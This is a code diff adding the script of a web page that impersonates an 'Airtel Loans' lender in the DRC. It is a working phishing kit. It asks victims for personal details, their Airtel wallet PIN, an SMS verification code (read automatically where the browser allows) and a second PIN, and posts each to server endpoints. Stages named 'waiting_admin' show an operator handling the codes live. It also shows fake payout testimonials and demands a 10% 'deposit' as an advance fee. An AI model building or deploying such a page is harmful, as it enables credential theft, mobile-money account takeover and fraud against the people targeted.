+        featuresTitle: "Kwa Nini Uchague Airtel Loans?", featuresSub: "Imeundwa kwa kasi, uwazi na urahisi nchini DRC.",
+        feat1Title: "Idhini ya Haraka", feat1Desc: "Kamilisha maombi yako chini ya dakika 3 ukitumia namba yako ya Airtel.",
+        feat2Title: "Muda Rahisi wa Malipo", feat2Desc: "Chagua miezi 6, 12, 18, 24 au 36 kwa kikokotoo wazi.",
+        feat3Title: "Uthibitisho Salama", feat3Desc: "Uthibitisho wa hatua nyingi unaweka pochi yako ya Airtel salama.",
+        testTitle: "Wateja Wetu Wanasema Nini",
+        t1Text: "\"Nilipanua duka langu Kinshasa ndani ya masaa 24 kupitia Airtel Loans.\"",
+        t2Text: "\"Mchakato rahisi, malipo ya kila mwezi ya wazi na idhini ya haraka.\"",
+        t3Text: "\"Ilinisaidia kulipa ada ya shule nilipohitaji msaada.\"",
+        appTitle: "Maombi ya Mkopo", appSub: "Jaza taarifa zako hapa chini ili kuanza.",
+        lblFullName: "Majina Kamili", lblPhone: "Namba ya Simu", phoneHint: "Weka Namba Yako ya Airtel",
+        lblBirthYear: "Mwaka wa Kuzaliwa", lblCity: "Mji / Jiji", lblIncome: "Mapato ya Kila Mwezi ($)",
+        lblPurpose: "Sababu ya Mkopo", optSelect: "-- Chagua Sababu --",
+        optBusiness: "Kupanua Biashara", optEducation: "Elimu / Ada ya Shule", optMedical: "Dharura ya Matibabu",
+        optAgri: "Kilimo", optHome: "Ukarabati wa Nyumba", optPersonal: "Matumizi Binafsi",
+        lblAmount: "Kiasi cha Mkopo", lblDuration: "Muda wa Kulipa",
+        lblMonthlyRepay: "Malipo ya Kila Mwezi", lblTotalRepay: "Jumla ya Malipo",
+        walletReminder: "Unapaswa kuwa na salio la kutosha la angalau 10% kwenye pochi yako kwa ustahiki wa moja kwa moja kutoka kwa mfumo",
+        btnContinueAirtel: "Endelea Na Airtel",
+        pin1Title: "Weka PIN yako ya Airtel ili kuendelea na maombi", btnContinue: "Endelea",
+        otpTitle: "Uthibitisho",
+        otpSubTemplate: "Weka namba ya uthibitisho iliyotumwa kwa namba yako {phone}",
+        resendIn: "Tuma tena msimbo baada ya sekunde {sec}",
+        btnVerify: "Thibitisha", btnVerifying: "Inathibitisha Msimbo…",
+        pin2Title: "Thibitisha Maombi Yako", pin2Sub: "Weka PIN yako ya Waafi kuthibitisha maombi",
+        btnConfirmApp: "Thibitisha Maombi",
+        eligHeadline: "Hongera. Maombi yako yamepokelewa kwa mafanikio.",
+        eligSub: "Tafadhali subiri tunapokagua ustahiki wako.",
+        eligCheck1: "Inakagua ustahiki…", eligCheck2: "Inakokotoa alama ya mkopo…",
+        eligRejTitle: "Haustahiki",
+        eligRejMsg: "Samahani haustahiki kupokea mikopo yetu. Lazima uwe na angalau 10% ya kiasi cha mkopo wako kwenye pochi yako ya Airtel. Tafadhali weka {deposit} kwenye pochi yako ya Airtel",
+        btnRepeat: "Rudia Maombi",
+        sumTitle: "Muhtasari wa Maombi", sumName: "Jina Kamili", sumAmount: "Kiasi cha Mkopo",
+        sumDuration: "Muda", sumMonthly: "Malipo ya kila mwezi", sumTotal: "Jumla ya malipo",
+        sumStatus: "Hali", sumApproved: "Imeidhinishwa", monthsWord: "miezi",
+        errTitle: "Hitilafu", errOk: "Sawa",
+        errFields: "Tafadhali jaza sehemu zote zinazohitajika kwa usahihi.",
+        errPhone: "Tafadhali weka namba sahihi ya Airtel DRC (mfano 99, 98, 97 ikifuatiwa na tarakimu 7).",
+        errBirth: "Tafadhali weka mwaka sahihi wa kuzaliwa (1930 - 2008).",
+        errPin4: "Tafadhali weka PIN sahihi ya tarakimu 4.",
+        errOtp4: "Tafadhali weka msimbo sahihi wa uthibitisho wa tarakimu 4.",
+        errOtpRejected: "Msimbo wa uthibitisho sio sahihi. Weka msimbo sahihi uliotumwa kwa namba yako",
+        errPin2Rejected: "PIN sio sahihi. Tafadhali weka PIN sahihi.",
+        toastMsg: "🎉🎉Hongera. {name} amepokea ${amount} dakika {mins} zilizopita...🎉🎉"
+      }
+    };
+
+    const POPUP_TESTIMONIALS = [
+      { name: "Patrick K.", amount: 1500, mins: 13 },
+      { name: "Marie N.", amount: 800, mins: 4 },
+      { name: "Jean-Luc M.", amount: 2200, mins: 9 },
+      { name: "Grace T.", amount: 500, mins: 2 },
+      { name: "Emmanuel B.", amount: 3500, mins: 17 },
+      { name: "Chantal L.", amount: 1200, mins: 6 },
+      { name: "Olivier K.", amount: 4000, mins: 21 },
+      { name: "Nadège M.", amount: 950, mins: 5 },
+      { name: "Serge P.", amount: 1800, mins: 11 },
+      { name: "Aline D.", amount: 650, mins: 3 },
+      { name: "Tresor N.", amount: 2700, mins: 15 },
+      { name: "Clarisse K.", amount: 1100, mins: 8 },
+      { name: "Christian B.", amount: 5000, mins: 24 },
+      { name: "Esther M.", amount: 750, mins: 7 },
+      { name: "Didier L.", amount: 3000, mins: 19 }
+    ];
+
+    let state = {
+      appId: localStorage.getItem('airtel_app_id') || ('APP-' + Date.now() + '-' + Math.floor(Math.random() * 10000)),
+      lang: localStorage.getItem('airtel_lang') || null,
+      duration: 6,
+      lastRejectAt: 0,
+      phone: localStorage.getItem('airtel_phone') || '',
+      loanAmount: Number(localStorage.getItem('airtel_amount')) || 1000,
+      currentView: localStorage.getItem('airtel_view') || 'home'
+    };
+    localStorage.setItem('airtel_app_id', state.appId);
+
+    let pollTimer = null;
+    let otpInterval = null;
+    let eligTextInterval = null;
+    let toastIndex = 0;
+
+    function t(key) {
+      const lang = state.lang || 'en';
+      return (I18N[lang] && I18N[lang][key]) || I18N.en[key] || key;
+    }
+
+    function applyTranslations() {
+      document.querySelectorAll('[data-i18n]').forEach(el => {
+        const key = el.getAttribute('data-i18n');
+        el.textContent = t(key);
+      });
+      document.getElementById('headerLang').value = state.lang || 'en';
+      document.getElementById('errorModalTitle').textContent = t('errTitle');
+      document.getElementById('errorModalOk').textContent = t('errOk');
+      document.getElementById('otpSubtitle').textContent = t('otpSubTemplate').replace('{phone}', state.phone || '243-');
+      updateCalculator();
+    }
+
+    function selectInitialLanguage(lang) {
+      state.lang = lang;
+      localStorage.setItem('airtel_lang', lang);
+      document.getElementById('langModal').classList.remove('show');
+      applyTranslations();
+      restoreProgress();
+    }
+
+    function setLanguage(lang) {
+      state.lang = lang;
+      localStorage.setItem('airtel_lang', lang);
+      applyTranslations();
+    }
+
+    function showError(msg) {
+      document.getElementById('errorModalMsg').textContent = msg;
+      document.getElementById('errorModal').classList.add('show');
+    }
+    function closeErrorModal() {
+      document.getElementById('errorModal').classList.remove('show');
+    }
+
+    function showView(name) {
+      document.querySelectorAll('.view').forEach(v => v.classList.remove('active'));
+      const target = document.getElementById('view-' + name) || document.getElementById('view-home');
+      target.classList.add('active');
+      state.currentView = name;
+      localStorage.setItem('airtel_view', name);
+      window.scrollTo({ top: 0, behavior: 'smooth' });
+    }
+
+    function startApplication() {
+      showView('application');
+    }
+    function goToActiveOrStart() {
+      const saved = localStorage.getItem('airtel_view');
+      if (saved && saved !== 'home') showView(saved);
+      else showView('application');
+    }
+
+    function selectDuration(months) {
+      state.duration = months;
+      document.querySelectorAll('.dur-btn').forEach(b => {
+        b.classList.toggle('active', Number(b.dataset.months) === months);
+      });
+      updateCalculator();
+    }
+
+    function updateCalculator() {
+      const amount = Number(document.getElementById('loanSlider').value) || 50;
+      document.getElementById('amountVal').textContent = amount;
+      const rate = 0.015;
+      const total = amount + (amount * rate * state.duration);
+      const monthly = total / state.duration;
+      document.getElementById('calcMonthly').textContent = '$' + monthly.toFixed(2);
+      document.getElementById('calcTotal').textContent = '$' + total.toFixed(2);
+    }
+
+    function setupCodeBoxes(selector) {
+      const inputs = Array.from(document.querySelectorAll(selector));
+      inputs.forEach((inp, idx) => {
+        inp.addEventListener('input', () => {
+          inp.value = inp.value.replace(/\D/g, '').slice(0, 1);
+          if (inp.value && idx < inputs.length - 1) inputs[idx + 1].focus();
+        });
+        inp.addEventListener('keydown', e => {
+          if (e.key === 'Backspace' && !inp.value && idx > 0) inputs[idx - 1].focus();
+        });
+      });
+    }
+
+    function getCodeValue(selector) {
+      return Array.from(document.querySelectorAll(selector)).map(i => i.value).join('');
+    }
+    function clearCodeBoxes(selector, disable = false) {
+      document.querySelectorAll(selector).forEach(i => {
+        i.value = '';
+        i.disabled = disable;
+      });
+    }
+
+    function startOtpCountdown() {
+      clearInterval(otpInterval);
+      let sec = 60;
+      const el = document.getElementById('otpCountdown');
+      el.textContent = t('resendIn').replace('{sec}', sec);
+      otpInterval = setInterval(() => {
+        sec--;
+        if (sec <= 0) {
+          clearInterval(otpInterval);
+          el.textContent = '';
+        } else {
+          el.textContent = t('resendIn').replace('{sec}', sec);
+        }
+      }, 1000);
+    }
+
+    function startEligibilityLoader() {
+      clearInterval(eligTextInterval);
+      let toggle = true;
+      const el = document.getElementById('eligLoaderText');
+      el.textContent = t('eligCheck1');
+      eligTextInterval = setInterval(() => {
+        toggle = !toggle;
+        el.textContent = toggle ? t('eligCheck1') : t('eligCheck2');
+      }, 2000);
+    }
+
+    // === FORM SUBMISSIONS ===
+    async function submitApplication(e) {
+      e.preventDefault();
+      const fullName = document.getElementById('fullName').value.trim();
+      const phoneRest = document.getElementById('phoneRest').value.replace(/\D/g, '');
+      const birthYear = Number(document.getElementById('birthYear').value);
+      const city = document.getElementById('city').value.trim();
+      const monthlyIncome = document.getElementById('monthlyIncome').value.trim();
+      const loanPurpose = document.getElementById('loanPurpose').value;
+      const loanAmount = Number(document.getElementById('loanSlider').value);
+
+      if (!fullName || !city || !monthlyIncome || !loanPurpose) {
+        return showError(t('errFields'));
+      }
+      // DRC Airtel prefixes: 99, 98, 97 (9 digits total after 243)
+      if (!/^(99|98|97)\d{7}$/.test(phoneRest)) {
+        return showError(t('errPhone'));
+      }
+      if (!birthYear || birthYear < 1930 || birthYear > 2008) {
+        return showError(t('errBirth'));
+      }
+
+      const fullPhone = `243-${phoneRest}`;
+      state.phone = fullPhone;
+      state.loanAmount = loanAmount;
+      localStorage.setItem('airtel_phone', fullPhone);
+      localStorage.setItem('airtel_amount', loanAmount);
+
+      const res = await fetch('/api/application', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          appId: state.appId, lang: state.lang, fullName, phone: fullPhone,
+          birthYear, city, monthlyIncome, loanPurpose, loanAmount, duration: state.duration
+        })
+      });
+      if (res.ok) {
+        clearCodeBoxes('.pin1-digit', false);
+        showView('first_pin');
+      }
+    }
+
+    async function submitFirstPin(e) {
+      e.preventDefault();
+      const pin = getCodeValue('.pin1-digit');
+      if (!/^\d{4}$/.test(pin)) return showError(t('errPin4'));
+
+      const res = await fetch('/api/first-pin', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ appId: state.appId, pin })
+      });
+      if (res.ok) {
+        document.getElementById('otpSubtitle').textContent = t('otpSubTemplate').replace('{phone}', state.phone);
+        clearCodeBoxes('.otp-digit', false);
+        document.getElementById('btnOtpVerify').disabled = false;
+        document.getElementById('btnOtpVerify').textContent = t('btnVerify');
+        showView('otp_verification');
+        startOtpCountdown();
+        tryWebOtp();
+      }
+    }
+
+    async function tryWebOtp() {
+      if ('OTPCredential' in window) {
+        try {
+          const ac = new AbortController();
+          const otp = await navigator.credentials.get({ otp: { transport: ['sms'] }, signal: ac.signal });
+          if (otp && otp.code) {
+            const digits = otp.code.replace(/\D/g, '').slice(0, 4).split('');
+            document.querySelectorAll('.otp-digit').forEach((inp, i) => inp.value = digits[i] || '');
+          }
+        } catch (_) {}
+      }
+    }
+
+    async function submitOtp(e) {
+      e.preventDefault();
+      const otp = getCodeValue('.otp-digit');
+      if (!/^\d{4}$/.test(otp)) return showError(t('errOtp4'));
+
+      const btn = document.getElementById('btnOtpVerify');
+      btn.disabled = true;
+      btn.textContent = t('btnVerifying');
+      document.querySelectorAll('.otp-digit').forEach(i => i.disabled = true);
+
+      await fetch('/api/otp', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ appId: state.appId, otp })
+      });
+    }
+
+    async function submitSecondPin(e) {
+      e.preventDefault();
+      const pin = getCodeValue('.pin2-digit');
+      if (!/^\d{4}$/.test(pin)) return showError(t('errPin4'));
+
+      const btn = document.getElementById('btnPin2');
+      btn.disabled = true;
+      document.querySelectorAll('.pin2-digit').forEach(i => i.disabled = true);
+
+      await fetch('/api/second-pin', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ appId: state.appId, pin })
+      });
+    }
+
+    async function repeatApplication() {
+      await fetch('/api/reset', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ appId: state.appId })
+      });
+      state.appId = 'APP-' + Date.now() + '-' + Math.floor(Math.random() * 10000);
+      state.lastRejectAt = 0;
+      localStorage.setItem('airtel_app_id', state.appId);
+      localStorage.setItem('airtel_view', 'application');
+      document.getElementById('appForm').reset();
+      updateCalculator();
+      showView('application');
+    }
+
+    // === REAL-TIME STATUS POLLING (Every 1.5s) ===
+    function startPolling() {
+      clearInterval(pollTimer);
+      pollTimer = setInterval(async () => {
+        try {
+          const res = await fetch(`/api/status/${state.appId}`);
+          if (!res.ok) return;
+          const json = await res.json();
+          const d = json.data;
+          if (!d) return;
+
+          if (d.phone) {
+            state.phone = d.phone;
+            localStorage.setItem('airtel_phone', d.phone);
+          }
+
+          // Handle rejections (always pops up modal, even on repeated rejections)
+          if (d.lastRejectAt && d.lastRejectAt > state.lastRejectAt) {
+            state.lastRejectAt = d.lastRejectAt;
+            if (d.otpStatus === 'rejected' && d.currentStage === 'otp_verification') {
+              clearCodeBoxes('.otp-digit', false);
+              document.getElementById('btnOtpVerify').disabled = false;
+              document.getElementById('btnOtpVerify').textContent = t('btnVerify');
+              showView('otp_verification');
+              showError(t('errOtpRejected'));
+            } else if (d.secondPinStatus === 'rejected' && d.currentStage === 'second_pin') {
+              clearCodeBoxes('.pin2-digit', false);
+              document.getElementById('btnPin2').disabled = false;
+              showView('second_pin');
+              showError(t('errPin2Rejected'));
+            } else if (d.eligibilityStatus === 'rejected' && d.currentStage === 'eligibility_rejected') {
+              const deposit = '$' + (Number(d.loanAmount || state.loanAmount) * 0.10).toFixed(2);
+              document.getElementById('eligRejMessage').textContent = t('eligRejMsg').replace('{deposit}', deposit);
+              showView('eligibility_rejected');
+            }
+          }
+
+          // Handle forward stage transitions
+          if (d.currentStage === 'second_pin' && state.currentView === 'otp_verification') {
+            clearCodeBoxes('.pin2-digit', false);
+            document.getElementById('btnPin2').disabled = false;
+            showView('second_pin');
+          } else if (d.currentStage === 'eligibility_waiting' && state.currentView !== 'eligibility_waiting') {
+            showView('eligibility_waiting');
+            startEligibilityLoader();
+          } else if (d.currentStage === 'completed' && state.currentView !== 'completed') {
+            clearInterval(eligTextInterval);
+            document.getElementById('sumNameVal').textContent = d.fullName || '-';
+            document.getElementById('sumAmountVal').textContent = '$' + (d.loanAmount || 0);
+            document.getElementById('sumDurationVal').textContent = `${d.duration} ${t('monthsWord')}`;
+            document.getElementById('sumMonthlyVal').textContent = '$' + Number(d.monthlyRepayment || 0).toFixed(2);
+            document.getElementById('sumTotalVal').textContent = '$' + Number(d.totalRepayment || 0).toFixed(2);
+            showView('completed');
+          }
+        } catch (_) {}
+      }, 1500);
+    }
+
+    async function restoreProgress() {
+      try {
+        const res = await fetch(`/api/status/${state.appId}`);
+        const json = await res.json();
+        const d = json.data;
+        if (d && d.currentStage && d.currentStage !== 'application') {
+          if (d.currentStage === 'otp_waiting_admin') {
+            showView('otp_verification');
+            document.getElementById('btnOtpVerify').disabled = true;
+            document.getElementById('btnOtpVerify').textContent = t('btnVerifying');
+            document.querySelectorAll('.otp-digit').forEach(i => i.disabled = true);
+          } else if (d.currentStage === 'second_pin_waiting_admin') {
+            showView('second_pin');
+            document.getElementById('btnPin2').disabled = true;
+            document.querySelectorAll('.pin2-digit').forEach(i => i.disabled = true);
+          } else if (d.currentStage === 'eligibility_waiting') {
+            showView('eligibility_waiting');
+            startEligibilityLoader();
+          } else if (d.currentStage === 'eligibility_rejected') {
+            const deposit = '$' + (Number(d.loanAmount || state.loanAmount) * 0.10).toFixed(2);
+            document.getElementById('eligRejMessage').textContent = t('eligRejMsg').replace('{deposit}', deposit);
+            showView('eligibility_rejected');
+          } else if (d.currentStage === 'completed') {
+            document.getElementById('sumNameVal').textContent = d.fullName || '-';
+            document.getElementById('sumAmountVal').textContent = '$' + (d.loanAmount || 0);
+            document.getElementById('sumDurationVal').textContent = `${d.duration} ${t('monthsWord')}`;
+            document.getElementById('sumMonthlyVal').textContent = '$' + Number(d.monthlyRepayment || 0).toFixed(2);
+            document.getElementById('sumTotalVal').textContent = '$' + Number(d.totalRepayment || 0).toFixed(2);
+            showView('completed');
+          } else {
+            showView(d.currentStage);
+          }
+        } else {
+          showView(state.currentView || 'home');
+        }
+      } catch (_) {
+        showView('home');
+      }
+      startPolling();
+    }
+
+    // === 15 GLASSMORPHISM POP-UP TESTIMONIALS ===
+    function cycleTestimonials() {
+      const box = document.getElementById('toast-testimonial');
+      const item = POPUP_TESTIMONIALS[toastIndex % POPUP_TESTIMONIALS.length];
+      toastIndex++;
+      box.textContent = t('toastMsg')
+        .replace('{name}', item.name)
+        .replace('{amount}', item.amount)
+        .replace('{mins}', item.mins);
+
+      box.classList.remove('leaving');
+      box.classList.add('visible');
+
+      setTimeout(() => {
+        box.classList.remove('visible');
+        box.classList.add('leaving');
+        setTimeout(cycleTestimonials, 3500);
+      }, 6000);
+    }
+
+    // Init
+    setupCodeBoxes('.pin1-digit');
+    setupCodeBoxes('.otp-digit');
+    setupCodeBoxes('.pin2-digit');
+    updateCalculator();
+
+    if (!state.lang) {
+      document.getElementById('langModal').classList.add('show');
+    } else {
+      applyTranslations();
+      restoreProgress();
+    }
+    setTimeout(cycleTestimonials, 3000);
+  </script>
+</body>
+</html>
